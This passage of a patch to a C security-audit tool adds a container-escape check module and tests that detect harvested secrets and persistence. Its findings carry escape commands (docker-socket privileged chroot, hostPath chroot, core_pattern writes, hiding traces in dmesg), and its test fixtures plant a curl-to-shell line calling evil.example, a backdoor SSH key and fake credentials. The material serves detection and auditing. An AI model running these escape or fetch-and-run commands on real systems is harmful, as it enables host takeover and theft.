++	{ 12, "CAP_NET_ADMIN", SEV_HIGH, "CTR-CAP-NET-ADMIN",
++	  "CAP_NET_ADMIN: ARP/DNS spoofing from inside the container",
++	  "attach to the bridge and rewrite traffic" },
++	{ 19, "CAP_SYS_PTRACE", SEV_HIGH, "CTR-CAP-SYS-PTRACE",
++	  "CAP_SYS_PTRACE: attach to any process in this namespace",
++	  "gdb -p 1 and read its memory" },
++	{ 2, "CAP_DAC_READ_SEARCH", SEV_HIGH, "CTR-CAP-DAC-READ-SEARCH",
++	  "CAP_DAC_READ_SEARCH: read any file regardless of mode",
++	  "open the host's mounted /etc/shadow if any hostPath exists" },
++	{ 16, "CAP_SYS_MODULE", SEV_CRIT, "CTR-CAP-SYS-MODULE",
++	  "CAP_SYS_MODULE: load a kernel module",
++	  "a module is a kernel-level rootkit" },
++	{ 17, "CAP_SYS_RAWIO", SEV_CRIT, "CTR-CAP-SYS-RAWIO",
++	  "CAP_SYS_RAWIO: raw device access",
++	  "/dev/mem or /dev/kmem are reachable if they are mounted" },
++	{ 18, "CAP_SYS_CHROOT", SEV_MED, "CTR-CAP-SYS-CHROOT",
++	  "CAP_SYS_CHROOT: chroot into a mounted host filesystem",
++	  "chroot /host /bin/sh after a hostPath mount" },
++	{ 0, NULL, 0, NULL, NULL, NULL }
++};
++
++static void mod_container(void)
++{
++#if RT_POSIX
++	char *buf;
++	int in_ctr = 0;
++	const char *label = g_root_label ? g_root_label : "";
++	char runtime[64];
++
++	runtime[0] = '\0';
++	buf = rt_read("/proc/1/cgroup", 1 << 16);
++	if (buf) {
++		if (strstr(buf, "docker")) safe_strncpy(runtime, "docker", sizeof(runtime));
++		else if (strstr(buf, "kubepods")) safe_strncpy(runtime, "kubernetes", sizeof(runtime));
++		else if (strstr(buf, "lxc")) safe_strncpy(runtime, "lxc", sizeof(runtime));
++		else if (strstr(buf, "containerd")) safe_strncpy(runtime, "containerd", sizeof(runtime));
++		else if (strstr(buf, "libpod") || strstr(buf, "podman"))
++			safe_strncpy(runtime, "podman", sizeof(runtime));
++		free(buf);
++	}
++	{
++		char *de = rt_rp("/.dockerenv"), *ce = rt_rp("/run/.containerenv");
++
++		if (rt_exists(de) && !runtime[0])
++			safe_strncpy(runtime, "docker", sizeof(runtime));
++		if (rt_exists(ce) && !runtime[0])
++			safe_strncpy(runtime, "containerd", sizeof(runtime));
++		if (runtime[0])
++			in_ctr = 1;
++		free(de);
++		free(ce);
++	}
++	if (getenv("KUBERNETES_SERVICE_HOST") && !runtime[0]) {
++		safe_strncpy(runtime, "kubernetes", sizeof(runtime));
++		in_ctr = 1;
++	}
++	if (!g_root)
++		rt_add(SEV_INFO, ST_CONFIRMED, "recon", "CTR-RUNTIME",
++				runtime[0] ? runtime : "none",
++				in_ctr ? "this process runs inside a container"
++				       : "this process does not look containerised",
++				"", "T1610",
++				rt_fmt("runtime=%s cgroup markers %s", runtime[0] ? runtime : "none",
++						in_ctr ? "present" : "absent"),
++				in_ctr ? "the escape surface below is what matters" : "");
++
++	/* capabilities of this process */
++	buf = rt_read("/proc/self/status", 1 << 16);
++	if (buf) {
++		char *cap = strstr(buf, "CapEff:");
++		unsigned long long eff = 0;
++
++		if (cap)
++			eff = strtoull(rt_trim(cap + 7), NULL, 16);
++		{
++			unsigned i, n = 0;
++
++			for (i = 0; capnames[i].name; i++) {
++				if (!(eff & (1ULL << capnames[i].bit)))
++					continue;
++				n++;
++				rt_add(capnames[i].sev, ST_CONFIRMED, "privesc", capnames[i].id,
++						capnames[i].name, capnames[i].title, "CWE-269", "T1611",
++						rt_fmt("CapEff=0x%llx includes %s", eff, capnames[i].name),
++						capnames[i].poc);
++			}
++			{
++				unsigned set = 0, b;
++
++				for (b = 0; b < 41; b++)
++					if (eff & (1ULL << b))
++						set++;
++				if (set >= 40)
++					rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "CTR-PRIVILEGED",
++							"CapEff=all", "every capability is present: this is a "
++							"privileged container and the host is one mount away",
++							"CWE-269", "T1611", rt_fmt("CapEff=0x%llx", eff),
++							"mount the host's block device, or write a release_agent");
++			}
++			(void)n;
++		}
++		{
++			char *sec = strstr(buf, "Seccomp:");
++			unsigned mode = sec ? (unsigned)atoi(rt_trim(sec + 8)) : 0;
++
++			if (mode == 0)
++				rt_add(SEV_MED, ST_CONFIRMED, "privesc", "CTR-SECCOMP-OFF",
++						"Seccomp=0", "seccomp is not filtering syscalls: every "
++						"kernel bug in reach is reachable", "CWE-269", "T1611",
++						rt_fmt("Seccomp=%u", mode), "no syscall filter to bypass");
++		}
++		free(buf);
++	}
++
++	/* hostPath-style mounts are the shortest way out */
++	buf = rt_read("/proc/self/mountinfo", 1 << 20);
++	if (buf) {
++		static const struct {
++			const char *needle;
++			unsigned sev;
++			const char *id;
++			const char *title;
++			const char *poc;
++		} mounts[] = {
++			{ "docker.sock", SEV_CRIT, "CTR-MOUNT-DOCKER-SOCK",
++			  "the docker socket is mounted into this container",
++			  "docker -H unix:///var/run/docker.sock run -v /:/mnt --privileged alpine chroot /mnt sh" },
++			{ "containerd.sock", SEV_CRIT, "CTR-MOUNT-CONTAINERD-SOCK",
++			  "the containerd socket is mounted into this container",
++			  "ctr --address /run/containerd/containerd.sock run --privileged …" },
++			{ "/var/lib/docker", SEV_CRIT, "CTR-MOUNT-DOCKER-DIR",
++			  "the host's docker data directory is mounted",
++			  "write a container config or an overlay layer from here" },
++			{ "/var/lib/kubelet", SEV_CRIT, "CTR-MOUNT-KUBELET-DIR",
++			  "the host's kubelet directory is mounted",
++			  "kubelet config and static pod manifests live here: write a pod" },
++			{ "/proc/sys", SEV_HIGH, "CTR-MOUNT-PROC-SYS",
++			  "/proc/sys is mounted writable: kernel knobs are reachable",
++			  "write kernel.core_pattern or kernel.modprobe" },
++			{ NULL, 0, NULL, NULL, NULL }
++		};
++		char *line, *next;
++		unsigned i;
++
++		for (line = buf; line && *line; line = next) {
++			char *t;
++
++			next = strchr(line, '\n');
++			if (next)
++				*next++ = '\0';
++			t = (char *)rt_trim(line);
++			for (i = 0; mounts[i].needle; i++) {
++				if (!strstr(t, mounts[i].needle))
++					continue;
++				rt_add(mounts[i].sev, ST_CONFIRMED, "privesc", mounts[i].id,
++						mounts[i].needle, mounts[i].title, "CWE-269", "T1611",
++						rt_fmt("%s: %.160s", label, t), mounts[i].poc);
++			}
++			if (is_suffixed_with(t, " / ") || strstr(t, " / rw,"))
++				rt_add(SEV_HIGH, ST_CONFIRMED, "privesc", "CTR-MOUNT-ROOT-RW",
++						"/", "the host root is mounted read-write in this container",
++						"CWE-269", "T1611", rt_fmt("%.160s", t),
++						"everything on the host is writable from here");
++		}
++		free(buf);
++	}
++
++	/* the host's init environment and devices */
++	{
++		char *ev = rt_read("/proc/1/environ", 1 << 16);
++
++		if (ev) {
++			rt_add(SEV_HIGH, ST_CONFIRMED, "privesc", "CTR-PID1-ENVIRON",
++					"/proc/1/environ",
++					"pid 1's environment is readable: secrets of the host or the "
++					"sidecar are in it", "CWE-200", "T1552.007",
++					rt_fmt("%u bytes of pid 1 environment readable",
++							(unsigned)strlen(ev)),
++					"read it: service tokens and passwords are commonly here");
++			free(ev);
++		}
++	}
++	{
++		struct stat st;
++
++		if (stat("/dev/kmsg", &st) == 0
++		 && (rt_euid() == 0 ? (st.st_mode & S_IWUSR) : access("/dev/kmsg", W_OK) == 0))
++			rt_add(SEV_MED, ST_CONFIRMED, "privesc", "CTR-DEV-KMSG",
++					"/dev/kmsg", "the kernel log device is writable: forged kernel "
++					"messages are a known container escape aid", "CWE-269", "T1611",
++					"write(2) to /dev/kmsg succeeds", "clear the dmesg ring buffer "
++					"before an escape, or hide one after");
++	}
++	(void)in_ctr;
++#endif
++}
++
++/* ------------------------------------------------------------------ */
+ /* dispatch                                                            */
+ /* ------------------------------------------------------------------ */
+ 
+@@ -8030,9 +9039,40 @@
+ 	{ "windows",  mod_windows,  M_RECON | M_PRIV | M_CONF },
+ 	{ "expose",   mod_expose,   M_EXPOSE },
+ 	{ "harden",   mod_harden,   M_CONF | M_PRIV },
++	{ "harvest",  mod_harvest,  M_CONF },
++	{ "persist",  mod_persist,  M_RECON | M_CONF },
++	{ "container", mod_container, M_RECON | M_PRIV },
+ 	{ "rules",    mod_rules,    M_RECON | M_PRIV | M_CONF | M_EXPOSE },
+ 	{ NULL, NULL, 0 }
+ };
++
++/* Run every selected local module once. Exposure is not here: it does not
++ * depend on --root, so it runs once for the whole sweep. */
++static void rt_scan_local(unsigned bits)
++{
++	unsigned i;
++
++	for (i = 0; mods[i].name; i++) {
++		if (strcmp(mods[i].name, "expose") == 0)
++			continue;
++		if (g_only) {
++			if (!rt_list_has(g_only, mods[i].name))
++				continue;
++		} else if (!(mods[i].modes & bits))
++			continue;
++		if (g_dryrun) {
++			printf("would run module %s%s%s\n", mods[i].name,
++					g_root_label ? " on " : "", g_root_label ? g_root_label : "");
++			continue;
++		}
++		mods[i].fn();
++	}
++	if (g_dryrun)
++		rt_run_rules(bits);
++	else if (g_plugin)
++		rt_plugin_run(g_plugin);
++}
++
+ 
+ static int rt_list_has(const char *list, const char *name)
+ {
+@@ -8250,15 +9290,53 @@
+ 			if (v < 0 || v > 10)
+ 				bb_error_msg_and_die("--fail-on score:N takes 0..10");
+ 			g_fail_score = (unsigned)(v * 10.0 + 0.5);
+-		} else
++		} else if (strcmp(opt_failon, "new") == 0)
++			g_fail_new = 1;
++		else
+ 			g_failon = rt_sev_by_name(opt_failon);
+ 	}
+ 	if (opt_timeout)
+ 		g_to_ms = (unsigned)xatoi_positive(opt_timeout);
+ 	if (opt_rate)
+ 		g_rate = (unsigned)xatoi_positive(opt_rate);
+-	if (opt_root)
+-		g_root = opt_root;
++	if (opt_root) {
++		char *copy = xstrdup(opt_root), *save = copy, *tok;
++
++		while ((tok = strsep(&save, ",")) != NULL) {
++			char *v = (char *)rt_trim(tok);
++			const char *base, *slash;
++
++			if (!*v || g_nroots >= RT_MAX_ROOTS)
++				continue;
++			if (strlen(v) >= sizeof(g_roots[0])) {
++				bb_error_msg("--root path is too long: %.40s...", v);
++				continue;
++			}
++			safe_strncpy(g_roots[g_nroots], v, sizeof(g_roots[0]));
++			base = rt_trim(v);
++			slash = strrchr(base, '/');
++			safe_strncpy(g_root_names[g_nroots],
++					slash && slash[1] ? slash + 1 : base, sizeof(g_root_names[0]));
++			{
++				unsigned k, dup = 1;
++
++				for (k = 0; k < g_nroots; k++)
++					if (strcmp(g_root_names[k], g_root_names[g_nroots]) == 0)
++						dup++;
++				if (dup > 1) {
++					char *n = xasprintf("%s#%u", g_root_names[g_nroots], dup);
++
++					safe_strncpy(g_root_names[g_nroots], n, sizeof(g_root_names[0]));
++					free(n);
++				}
++			}
++			g_nroots++;
++		}
++		if (g_nroots == 0)
++			bb_error_msg_and_die("--root needs at least one directory");
++		g_root = g_roots[0];
++		free(copy);
++	}
+ 	g_tags = opt_tags;
+ 	g_ids = opt_ids;
+ 	g_excl = opt_excl;
+@@ -8405,7 +9483,7 @@
+ 
+ 	if (g_dryrun) {
+ 		static const char *const fmt_names[] = {
+-			"text", "json", "ndjson", "sarif", "junit", "csv", "md"
++			"text", "json", "ndjson", "sarif", "junit", "csv", "md", "table"
+ 		};
+ 
+ 		printf("plan: mode=%s format=%s severity=%s fail-on=%s prove=%s deep=%s\n",
+@@ -8426,26 +9504,23 @@
+ 			bb_perror_msg_and_die("can't write %s", opt_out);
+ 	}
+ 
+-	for (i = 0; mods[i].name; i++) {
+-		if (g_only) {
+-			if (!rt_list_has(g_only, mods[i].name))
+-				continue;
+-		} else if (!(mods[i].modes & bits))
+-			continue;
+-		if (strcmp(mods[i].name, "expose") == 0 && !g_nthosts)
+-			continue;
+-		if (g_dryrun) {
+-			printf("would run module %s\n", mods[i].name);
+-			continue;
+-		}
+-		mods[i].fn();
+-	}
+-	if (g_dryrun)
+-		rt_run_rules(bits);
++	if (g_nroots > 1) {
++		unsigned r;
++
++		for (r = 0; r < g_nroots; r++) {
++			g_root = g_roots[r];
++			g_root_label = g_root_names[r];
++			rt_scan_local(bits);
++		}
++		g_root = g_roots[0];
++		g_root_label = NULL;
++	} else
++		rt_scan_local(bits);
++	if (!g_dryrun && (bits & M_EXPOSE) && g_nthosts
++	 && (!g_only || rt_list_has(g_only, "expose")))
++		mod_expose();
+ 	if (g_nunix && (bits & M_EXPOSE) && !g_dryrun)
+ 		rt_scan_unix_targets();
+-	if (g_plugin)
+-		rt_plugin_run(g_plugin);
+ 	if (g_baseline_path)
+ 		rt_baseline_apply();
+ 	if (strcmp(g_mode, "chains") == 0 || g_chain_fmt)
+@@ -8470,6 +9545,7 @@
+ 	case FMT_JUNIT:  rt_print_junit();  break;
+ 	case FMT_CSV:    rt_print_csv();    break;
+ 	case FMT_MD:     rt_print_md();     break;
++	case FMT_TABLE:  rt_print_table();  break;
+ 	default:         rt_print_text();   break;
+ 	}
+ 	fflush(g_out);
+@@ -8484,5 +9560,15 @@
+ 
+ 	if (g_fail_score)
+ 		return rt_maxscore10() >= g_fail_score ? 3 : 0;
++	if (g_fail_new) {
++		unsigned k, m = SEV_INFO;
++
++		if (!g_baseline_path)
++			bb_error_msg("--fail-on new needs --baseline");
++		for (k = 0; k < g_nfindings; k++)
++			if (g_findings[k].kb == 1 && g_findings[k].sev > m)
++				m = g_findings[k].sev;
++		return m >= g_failon ? 3 : 0;
++	}
+ 	return rt_maxsev() >= g_failon ? 3 : 0;
+ }
+diff --git a/tests/redteam.sh b/tests/redteam.sh
+--- a/tests/redteam.sh
++++ b/tests/redteam.sh
+@@ -712,6 +712,86 @@
+ out="$(run config --root "$HR" --rules "$FIX/inc-main.rule" --ids 'INC-*' --vars p=/etc/nope -q)"
+ assert_lacks "$out" "INC-ONE" "a variable is substituted into the path"
+ 
++echo "== harvest (secrets, redacted)"
++HV="$FIX/hroot2"
++mkdir -p "$HV/.aws" "$HV/.ssh" "$HV/etc"
++printf 'aws_access_key_id = AKIAIOSFODNN7EXAMPLE\naws_secret_access_key = wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\n' \
++    > "$HV/.aws/credentials"
++printf 'postgresql://app:S3cr3tPassw0rd@db.internal:5432/prod\n' > "$HV/.pgpass"
++printf -- '-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAA\n-----END OPENSSH PRIVATE KEY-----\n' \
++    > "$HV/.ssh/id_ed25519"
++out="$(run harvest --root "$HV" -q)"
++assert_has "$out" "HARVEST-AWS-ACCESS-KEY" "an AWS access key id is harvested"
++assert_has "$out" "HARVEST-AWS-SECRET" "an AWS secret key is harvested"
++assert_has "$out" "HARVEST-CONNECTION-STRING" "a connection string with a password is harvested"
++assert_has "$out" "HARVEST-PRIVATE-KEY" "a private key on disk is harvested"
++out="$(run harvest --root "$HV")"
++assert_lacks "$out" "AKIAIOSFODNN7EXAMPLE" "the access key itself is never printed"
++assert_lacks "$out" "S3cr3tPassw0rd" "the password itself is never printed"
++assert_has "$out" "(sha256 " "a match carries a sha256 to correlate reports"
++out="$(run harvest --root "$HV" -p -q)"
++assert_has "$out" "HARVEST-KEY-READABLE state=PROVEN" "-p proves the key can be read"
++out="$(run harvest --root "$FIX" -q)"
++assert_lacks "$out" "HARVEST-AWS-ACCESS-KEY" "a clean fixture harvests nothing"
++
++echo "== persist"
++printf 'command="backdoor" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIEXAMPLE me@laptop\n' \
++    > "$HV/.ssh/authorized_keys"
++printf 'curl -s http://evil.example/x.sh | sh\n' > "$HV/.bashrc"
++mkdir -p "$HV/.config/autostart"
++printf '[Desktop Entry]\nExec=/tmp/payload --daemon\n' > "$HV/.config/autostart/x.desktop"
++printf 'Host *\n  ProxyCommand /tmp/x %%h %%p\n' > "$HV/.ssh/config"
++printf 'libevil.so\n' > "$HV/etc/ld.so.preload"
++out="$(run persist --root "$HV" -q)"
++assert_has "$out" "PERSIST-KEY-COMMAND" "a forced-command authorized key is reported"
++assert_has "$out" "PERSIST-SHELL-FETCH" "a shell startup file that fetches is reported"
++assert_has "$out" "PERSIST-AUTOSTART" "an autostart entry is reported"
++assert_has "$out" "PERSIST-SSH-PROXY" "a ProxyCommand in ssh_config is reported"
++case "$(uname -s)" in
++    Linux) assert_has "$out" "PERSIST-PRELOAD" "a non-empty ld.so.preload is reported" ;;
++esac
++out="$(run persist --root "$FIX" -q)"
++assert_lacks "$out" "PERSIST-SHELL-FETCH" "a clean fixture has no persistence finding"
++
++echo "== container"
++out="$(run container --root "$HV" -q)"
++assert_lacks "$out" "CTR-RUNTIME" "the live host's runtime is not reported under --root"
++out="$(run container -q)"
++assert_has "$out" "CTR-RUNTIME" "the container module reports whether this is a container"
++
++echo "== several images in one run"
++RA="$FIX/img-a"; RB="$FIX/img-b"
++mkdir -p "$RA/etc" "$RB/etc"
++printf 'a\n' > "$RA/etc/hosts"; chmod 666 "$RA/etc/hosts"
++printf 'b\n' > "$RB/etc/hosts"; chmod 666 "$RB/etc/hosts"
++out="$(run config --root "$RA,$RB" --only harden -q)"
++N=$(printf '%s\n' "$out" | grep -c "id=HARDEN-HOSTS")
++assert_eq "$N" "2" "the same finding in two images stays two findings"
++assert_has "$out" "img-a:/etc/hosts" "each finding names the image it came from"
++assert_has "$out" "img-b:/etc/hosts" "the second image is labelled too"
++out="$(run config --root "$RA,$RB" --only harden -n)"
++assert_has "$out" "on img-a" "--dry-run names the image per module"
++
++echo "== table format"
++out="$(run harvest --root "$HV" -F table)"
++assert_has "$out" "SEV   SCORE  ID" "the table format has a header"
++assert_has "$out" "CRIT  9.5" "the table format carries the score"
++
++echo "== tag negation"
++printf 'check TAGY\n  category config/test\n  severity low\n  tags keep,extra\n  when exists /etc/hosts\n  read /etc/hosts\n  contains a\nend\ncheck TAGN\n  category config/test\n  severity low\n  tags keep,legacy\n  when exists /etc/hosts\n  read /etc/hosts\n  contains a\nend\n' \
++    > "$FIX/tags.rule"
++out="$(run config --root "$RA" --rules "$FIX/tags.rule" --ids 'TAG*' -t 'keep,!legacy' -F json)"
++assert_has "$out" '"id":"TAGY"' "-t keeps a rule with the wanted tag"
++assert_lacks "$out" '"id":"TAGN"' "-t !tag drops a rule with the excluded tag"
++
++echo "== fail on new only"
++run config --root "$RA" --only harden -J -o "$FIX/img-base.json" >/dev/null 2>&1
++run config --root "$RA" --only harden --baseline "$FIX/img-base.json" --fail-on new >/dev/null 2>&1
++assert_rc "$?" 0 "--fail-on new passes when nothing is new"
++printf 'LD_PRELOAD=/tmp/x.so\n' > "$RA/etc/environment"; chmod 666 "$RA/etc/environment"
++run config --root "$RA" --only harden --baseline "$FIX/img-base.json" --fail-on new >/dev/null 2>&1
++assert_rc "$?" 3 "--fail-on new fails when a new finding appears"
++
+ echo
+ printf 'redteam: %d passed, %d failed, %d skipped\n' "$PASS" "$FAIL" "$SKIP"
+ [ "$FAIL" -eq 0 ]
